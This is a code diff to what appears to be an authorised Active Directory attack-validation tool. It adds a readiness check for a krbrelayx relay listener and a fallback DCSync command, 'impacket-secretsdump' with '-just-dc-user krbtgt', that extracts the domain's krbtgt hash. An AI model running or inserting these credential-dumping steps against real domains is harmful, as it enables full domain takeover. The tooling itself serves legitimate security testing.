@@ -47,7 +47,7 @@ from .. import netresolve
 from ._reveal_common import key_material, dump_hashes
 from .base import (SecretReveal, ValidationExecutor, ExecutorContext, StepRecord, RunResult,
                    redact_argv)
-from .process_manager import poll_for_capture
+from .process_manager import SubprocessProcessManager, poll_for_capture
 from .coercion import COERCION_METHODS, coercion_trigger_argv, machine_account, _short_name
 
 
@@ -231,6 +231,19 @@ class UnconstrainedDelegExecutor(ValidationExecutor):
                 record("start_listener", listener_argv, None, False, note=f"spawn failed: {exc}")
                 errors.append("listener_start_failed")
                 return finish_artifact(steps, gate, mutation, None, False, errors)
+            if isinstance(ctx.proc_manager, SubprocessProcessManager):
+                _ready_output, listener_ready = poll_for_capture(
+                    ctx.proc_manager, handle,
+                    success=lambda output: "Servers started, waiting for connections" in output,
+                    interval_s=max(0.05, cfg.poll_interval_s),
+                    timeout_s=min(5, cfg.tool_timeout_s),
+                )
+                if not listener_ready:
+                    ctx.proc_manager.stop(handle)
+                    record("start_listener", listener_argv, None, False,
+                           note="listener did not become ready")
+                    errors.append("listener_start_failed")
+                    return finish_artifact(steps, gate, mutation, None, False, errors)
             record("start_listener", listener_argv, None, True,
                    note=f"krbrelayx on {where}")
 
@@ -280,6 +293,22 @@ class UnconstrainedDelegExecutor(ValidationExecutor):
             res = ctx.runner.run(dcsync_argv, timeout=cfg.tool_timeout_s,
                                  env={"KRB5CCNAME": ccache}, cwd=str(run_dir))
             hashes = dump_hashes(self.technique, (res.stdout or "") + "\n" + (res.stderr or ""))
+            if not any(r.principal.replace("/", "\\").rsplit("\\", 1)[-1]
+                       .casefold() == "krbtgt" for r in hashes):
+                # Hardened DCs can reject a full DRSUAPI dump through SPN
+                # target-name validation while still permitting the scoped
+                # krbtgt replication proof. Keep one public dcsync step and
+                # never expose either command's returned credential material.
+                dcsync_argv = [
+                    "impacket-secretsdump", "-k", "-no-pass",
+                    "-just-dc-user", "krbtgt", "-dc-ip", cfg.dc_ip,
+                    f"{cfg.domain}/{sam}@{victim_dc}",
+                ]
+                res = ctx.runner.run(dcsync_argv, timeout=cfg.tool_timeout_s,
+                                     env={"KRB5CCNAME": ccache}, cwd=str(run_dir))
+                hashes = dump_hashes(
+                    self.technique, (res.stdout or "") + "\n" + (res.stderr or ""),
+                )
             artifact["_reveal"].extend(hashes)
             dcsync_ok = bool(res.returncode == 0 and not res.error and not res.timed_out
                              and any(r.principal.replace("/", "\\").rsplit("\\", 1)[-1]
